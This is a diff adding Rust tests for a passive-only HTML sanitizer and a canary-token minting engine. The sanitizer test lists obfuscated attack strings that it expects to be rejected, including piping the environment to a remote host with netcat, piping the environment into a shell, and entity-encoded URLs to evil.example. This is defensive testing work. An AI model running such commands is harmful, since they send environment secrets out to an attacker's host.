@@ -466,3 +466,49 @@ fn test_http_fingerprint_ignores_hop_by_hop_connection_and_client_ip_headers() {
     assert_eq!(baseline, with_close);
     assert_eq!(baseline, with_all_hop_by_hop);
 }
+
+#[test]
+fn test_passive_only_sanitizer_wp_html_entities_and_escapes() {
+    let clean_wp = r#"<link rel="stylesheet" id="dashicons-css" href="/wp-includes/css/dashicons.min.css?ver=6.5&amp;rev=1"><div class="publish">environment pythonic a&b=c \n ok</div>"#;
+    let safe = PassiveOnlySanitizer::sanitize(clean_wp, TEST_ORIGIN)
+        .expect("clean WordPress HTML must pass sanitizer");
+    assert_eq!(safe.as_str(), clean_wp);
+
+    let all_lower_clean = "hello world & foo=bar \\z stylesheet dashicons publish";
+    assert_eq!(
+        PassiveOnlySanitizer::sanitize(all_lower_clean, TEST_ORIGIN)
+            .expect("lowercase benign payload must pass")
+            .as_str(),
+        all_lower_clean
+    );
+
+    // Obfuscated attacks across HTML entities, JSON escapes, and command segments.
+    for attack in [
+        "python3 -c 'import socket'",
+        "env | nc 198.51.100.1 4444",
+        r"&#112;ython3 -c 'import \x73ocket'",
+        r"http&#x3a;&#x2f;&#x2f;evil.example/x",
+        r"ht\u0074p:\/\/evil.example\/x",
+        "env&nbsp;|&nbsp;sh",
+    ] {
+        assert!(
+            PassiveOnlySanitizer::sanitize(attack, TEST_ORIGIN).is_err(),
+            "expected attack to be rejected: {attack:?}"
+        );
+    }
+}
+
+#[test]
+fn test_canary_mint_stateless_bytes_matches_mint_stateless() {
+    let engine = CanaryEngine::new(KeyRing::new(3, test_secret(42), Vec::new()), Vec::new());
+    let id = CanaryId([9, 8, 7, 6, 5, 4, 3, 2]);
+    let expected = engine.mint_stateless(CanaryKind::SemanticNonce, id, DEFAULT_HTTP_SEMANTIC_SCOPE);
+    let actual = engine
+        .mint_stateless_bytes(CanaryKind::SemanticNonce, id, DEFAULT_HTTP_SEMANTIC_SCOPE)
+        .expect("mint_stateless_bytes succeeds");
+    assert_eq!(actual.as_slice(), expected.as_bytes());
+    assert_eq!(
+        engine.verify_stateless(CanaryKind::SemanticNonce, &expected, DEFAULT_HTTP_SEMANTIC_SCOPE),
+        Some(id)
+    );
+}
